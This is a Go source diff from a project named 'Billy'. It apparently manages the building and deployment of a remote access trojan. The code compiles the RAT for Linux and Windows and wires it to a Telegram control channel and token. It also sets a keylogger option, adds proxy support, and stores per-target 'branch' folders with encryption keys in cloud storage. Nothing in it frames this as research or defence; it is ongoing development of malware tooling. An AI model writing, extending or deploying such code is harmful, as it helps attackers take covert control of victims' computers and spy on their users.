@@ -9,9 +9,11 @@ import (
 	"Billy/domain/storage"
 	"Billy/internal/branch"
 	"Billy/internal/cli"
+	"context"
 	"crypto/rand"
 	"encoding/json"
 	"fmt"
+	"io"
 	"os"
 	"os/exec"
 	"path/filepath"
@@ -19,6 +21,10 @@ import (
 )
 
 func GetBranches(storage storage.CloudStorage, branchManager *branch.Manager) ([]*branch.Branch, error) {
+	if err := cleanBrokenBranches(storage, branchManager); err != nil {
+		return nil, err
+	}
+
 	if err := storage.CheckTokenValid(); err != nil {
 		return nil, err
 	}
@@ -35,7 +41,11 @@ func GetBranches(storage storage.CloudStorage, branchManager *branch.Manager) ([
 	return branches, nil
 }
 
-func AddBranch(storageInfo *storage.StorageInfo, storage storage.CloudStorage, branchManager *branch.Manager, branchName string, controlChannelInfo controlChannel.ControlChannelInfo, controlChannelToken, telegramID string) error {
+func AddBranch(storageInfo *storage.StorageInfo, storage storage.CloudStorage, branchManager *branch.Manager, branchName string, controlChannelInfo controlChannel.ControlChannelInfo, controlChannelToken, telegramID string, proxyURL string) error {
+	if err := cleanBrokenBranches(storage, branchManager); err != nil {
+		return err
+	}
+
 	if err := storage.CheckTokenValid(); err != nil {
 		return err
 	}
@@ -65,7 +75,7 @@ func AddBranch(storageInfo *storage.StorageInfo, storage storage.CloudStorage, b
 		return err
 	}
 
-	if err := createLocalBranchStructure(tmpDir, telegramID, *encryptionKeys); err != nil {
+	if err := createLocalBranchStructure(tmpDir, telegramID, *encryptionKeys, proxyURL); err != nil {
 		return err
 	}
 
@@ -75,11 +85,16 @@ func AddBranch(storageInfo *storage.StorageInfo, storage storage.CloudStorage, b
 
 	cli.InfoPrefix("Uploading branch dir...")
 	remotePath := branch.Path
-	return storage.UploadDir(tmpDir, remotePath)
 
+	ctx := context.Background()
+	if err := storage.UploadDir(ctx, tmpDir, remotePath); err != nil {
+		return err
+	}
+
+	return save(storage, branch, tmpDir)
 }
 
-func createLocalBranchStructure(tmpDir string, userID string, encryptionKeys encryption.EncryptionKeys) error {
+func createLocalBranchStructure(tmpDir string, userID string, encryptionKeys encryption.EncryptionKeys, proxyURL string) error {
 	os.MkdirAll(filepath.Join(tmpDir, constants.BinDir), 0755)
 	os.MkdirAll(filepath.Join(tmpDir, constants.LogsDir), 0755)
 
@@ -94,6 +109,7 @@ func createLocalBranchStructure(tmpDir string, userID string, encryptionKeys enc
 		Language:   "en",
 		Keylogger:  0,
 		MainUserID: userID,
+		ProxyURL:   proxyURL,
 	}
 
 	branchConfig := settings.SettingsRoot{
@@ -188,17 +204,6 @@ func compileRAT(tmpDir string, controlChannelName, controlChannelToken, branchPa
 		return fmt.Errorf("linux build failed: %v\nCompiler output:\n%s", err, string(out))
 	}
 
-	// ====================================================================
-	// [DEBUG ONLY] Локальная копия для быстрых тестов (УДАЛИТЬ ПЕРЕД РЕЛИЗОМ)
-	// ====================================================================
-	os.RemoveAll("/tmp/Billy_test")
-	_ = os.MkdirAll("/tmp/Billy_test", 0755)
-	if input, err := os.ReadFile(outputPathLinux); err == nil {
-		_ = os.WriteFile("/tmp/Billy_test/Billy", input, 0755)
-		cli.InfoPrefix("[DEBUG] Copied binary to /tmp/Billy_test/Billy")
-	}
-	// ====================================================================
-
 	cli.InfoPrefix("Compiling Billy for windows...")
 	if out, err := cmdWindows.CombinedOutput(); err != nil {
 		return fmt.Errorf("windows build failed: %v\nCompiler output:\n%s", err, string(out))
@@ -207,7 +212,34 @@ func compileRAT(tmpDir string, controlChannelName, controlChannelToken, branchPa
 	return nil
 }
 
+func copyPath(dst string, src string) error {
+	if _, err := os.Stat(dst); err == nil {
+		if err := os.Remove(dst); err != nil {
+			return err
+		}
+	}
+
+	srcFile, err := os.Open(src)
+	if err != nil {
+		return err
+	}
+	defer srcFile.Close()
+
+	dstFile, err := os.Create(dst)
+	if err != nil {
+		return err
+	}
+	defer dstFile.Close()
+
+	_, err = io.Copy(dstFile, srcFile)
+	return err
+}
+
 func DeleteBranch(storage storage.CloudStorage, branchManager *branch.Manager, branchName string) error {
+	if err := cleanBrokenBranches(storage, branchManager); err != nil {
+		return err
+	}
+
 	if err := storage.CheckTokenValid(); err != nil {
 		return err
 	}
@@ -240,12 +272,36 @@ func DeleteBranch(storage storage.CloudStorage, branchManager *branch.Manager, b
 		return err
 	}
 
-	return nil
+	return deleteSavedBranch(branch)
+
 }
 
-func ManageBranch(storage storage.CloudStorage) error {
-	if err := InitStorageStructure(storage); err != nil {
+func cleanBrokenBranches(storage storage.CloudStorage, branchManager *branch.Manager) error {
+	branches, err := branchManager.GetBranches()
+	if err != nil {
 		return err
+	}
+
+	branches_dirs, err := storage.ListDir(constants.BranchesDir)
+	if err != nil {
+		return err
+	}
+
+	branches_to_clean := []string{}
+	for _, b := range branches_dirs {
+		exists := false
+		for _, exists_branch := range branches {
+			if b == filepath.Base(exists_branch.Path) {
+				exists = true
+			}
+		}
+		if !exists {
+			branches_to_clean = append(branches_to_clean, b)
+		}
+	}
+
+	for _, b := range branches_to_clean {
+		storage.Delete(filepath.Join(constants.BranchesDir, b), true)
 	}
 
 	return nil
